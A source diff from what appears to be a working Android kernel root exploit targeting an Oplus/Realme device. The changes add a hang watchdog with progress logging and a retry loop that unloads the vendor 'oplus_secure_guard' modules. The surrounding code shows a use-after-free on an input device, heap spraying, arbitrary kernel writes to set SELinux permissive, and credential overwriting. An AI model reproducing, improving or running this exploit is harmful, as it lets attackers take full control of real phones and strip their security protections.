@@ -4570,6 +4570,35 @@ struct tool_opts {
      * place, so commit_creds() sees cred == real_cred.  A detached holder
      * records PARKED and keeps the armed descriptors alive.
      */
+/* --- progress + hang watchdog ---------------------------------------- */
+/* 99491 real_cred 在 RMX3946/6.18.21 上出现过 anchor 之后 480s 无任何输出：
+ * 加阶段打印（stdout，走 pty 立刻落盘）和 SIGALRM 看门狗，卡住时每 15s
+ * 把当前阶段打到日志里，便于定位是哪个调用。 */
+static volatile const char *g_wd_stage;
+
+static void wd_handler(int sig)
+{
+    const char *p = g_wd_stage ? g_wd_stage : "?";
+
+    (void)sig;
+    (void)!write(1, "[wd] stuck in ", 14);
+    (void)!write(1, p, strlen(p));
+    (void)!write(1, "\n", 1);
+    alarm(15);
+}
+
+static void wd_stage(const char *stage)
+{
+    g_wd_stage = stage;
+    alarm(30);
+}
+
+static void wd_done(void)
+{
+    g_wd_stage = NULL;
+    alarm(0);
+}
+
 static int run_real_cred(struct anchor *a, unsigned long long base,
                          unsigned long long slide, const struct tool_opts *o)
 {
@@ -4597,18 +4626,33 @@ static int run_real_cred(struct anchor *a, unsigned long long base,
         signal(SIGHUP, SIG_IGN);
         signal(SIGTERM, SIG_IGN);
         signal(SIGINT, SIG_IGN);
+        signal(SIGALRM, wd_handler);
+        wd_stage("real_cred:pin_cpu");
+        printf("[prog] run_real_cred cpu=%d spray=%ld spread=%ld\n",
+               cpu, spray_n, spread_ms);
+        fflush(stdout);
         if (pin_cpu(cpu) != 0) {
             perror("sched_setaffinity");
             return 1;
         }
+        wd_stage("real_cred:spray_setup");
+        printf("[prog] pin_cpu ok -> spray_setup\n");
+        fflush(stdout);
         if (spray_setup() < 0)
             return 1;
+        printf("[prog] spray_setup ok\n");
+        fflush(stdout);
         /* Create the uinput trigger before the UAF.  Its input_dev,
          * absinfo and evdev objects are kmalloc-2k; if they were created
          * after the touch input_dev is freed they could take the dangling
          * slot and the pad report would treat them as input_dev. */
+        wd_stage("real_cred:uinput_trigger_open");
+        printf("[prog] uinput_trigger_open ...\n");
+        fflush(stdout);
         if (uinput_trigger_open() < 0)
             PLOG("uinput pre-open failed; pad chain only\n");
+        printf("[prog] uinput_trigger_open returned\n");
+        fflush(stdout);
         /* Bootstrap, self-cell, the input_dev_list walk, the sniff/scan
          * and the grab stores all still spend pad fires; keep headroom
          * for read retries. */
@@ -4630,6 +4674,9 @@ static int run_real_cred(struct anchor *a, unsigned long long base,
          * guaranteed read failures. */
         for (int sc_try = 0; ; sc_try++) {
             ok = 0;
+            wd_stage("real_cred:pchain_first");
+            printf("[prog] pchain_first sc_try=%d ...\n", sc_try);
+            fflush(stdout);
             if (pchain_first(&pa, p0, EV_PWR, (unsigned)((p0 >> 16) & 0xffff),
                              (int)(p0 >> 32), spray_n, spread_ms) < 0) {
                 if (sc_try < 2) {
@@ -4639,6 +4686,9 @@ static int run_real_cred(struct anchor *a, unsigned long long base,
                 }
                 abort_armed_and_park("bootstrap fire failed");
             }
+            printf("[prog] pchain_first returned\n");
+            fflush(stdout);
+            wd_stage("real_cred:selfcell");
             for (i = 0; i < 12 && !ok; i++) {
                 if (pc_write(&pa, base + UHID_HEAD_OFF, 0x17,
                              (int)(p0 & 0xffffffff), spray_n) < 0)
@@ -4676,6 +4726,7 @@ static int run_real_cred(struct anchor *a, unsigned long long base,
         memcpy(prev, buf, sizeof(prev));
         g_spread_ms = 0;
         printf("[+] self cell %#llx\n", p0);
+        wd_stage("real_cred:after_selfcell");
         PLOG("self cell installed\n");
 
         /* A\(DAGGER) probe: uhid->rd_data is a 4096-byte kmemdup() object whose
@@ -4843,6 +4894,7 @@ static int run_real_cred(struct anchor *a, unsigned long long base,
             }
         }
         printf("[+] task pointer verified through comm\n");
+        wd_stage("real_cred:selinux");
         PLOG("task verified\n");
 
         /* 7. SELinux permissive.  Eight zero bytes at selinux_state also
@@ -5020,6 +5072,7 @@ static int run_real_cred(struct anchor *a, unsigned long long base,
         if (!ok)
             abort_armed_and_park("selinux_state write did not land");
         printf("[+] SELinux permissive (policy live)\n");
+        wd_stage("real_cred:cred");
         PLOG("selinux off\n");
         /* Protect the holder (and this shell) from the only unsolicited
          * holder death besides shutdown: lmkd/OOM.  Written while
@@ -5145,11 +5198,38 @@ static int run_real_cred(struct anchor *a, unsigned long long base,
          * and reboots.  real_cred is valid again here, so this is the first
          * safe place to unload it -- long before late-load.sh does. */
         {
-            long dr = syscall(__NR_delete_module, "oplus_secure_guard_new",
-                              O_NONBLOCK);
+            static const char *const gnames[] = {"oplus_secure_guard_new",
+                                                 "oplus_secure_guard"};
+            int gpresent = 0;
+            long dr = 0;
+            int de = 0;
+            int gleft = 0;
 
-            PLOG("early guard rmmod rc=%ld errno=%d left=%d\n", dr, errno,
-                 access("/sys/module/oplus_secure_guard_new", F_OK) == 0);
+            for (int ga = 0; ga < 3; ga++) {
+                gpresent = 0;
+                for (int gi = 0; gi < 2; gi++) {
+                    char gp[96];
+
+                    snprintf(gp, sizeof(gp), "/sys/module/%s", gnames[gi]);
+                    if (access(gp, F_OK) != 0)
+                        continue;
+                    gpresent = 1;
+                    errno = 0;
+                    dr = syscall(__NR_delete_module, gnames[gi], O_NONBLOCK);
+                    de = errno;
+                    PLOG("early guard attempt=%d %s rmmod rc=%ld errno=%d\n",
+                         ga, gnames[gi], dr, de);
+                }
+                gleft = access("/sys/module/oplus_secure_guard_new",
+                               F_OK) == 0
+                        || access("/sys/module/oplus_secure_guard",
+                                  F_OK) == 0;
+                if (!gpresent || !gleft)
+                    break;
+                usleep(30000);
+            }
+            PLOG("early guard present=%d rmmod rc=%ld errno=%d left=%d\n",
+                 gpresent, dr, de, gleft);
         }
 
         /* 10b. Make cred == real_cred.  A record at real_cred-2 writes
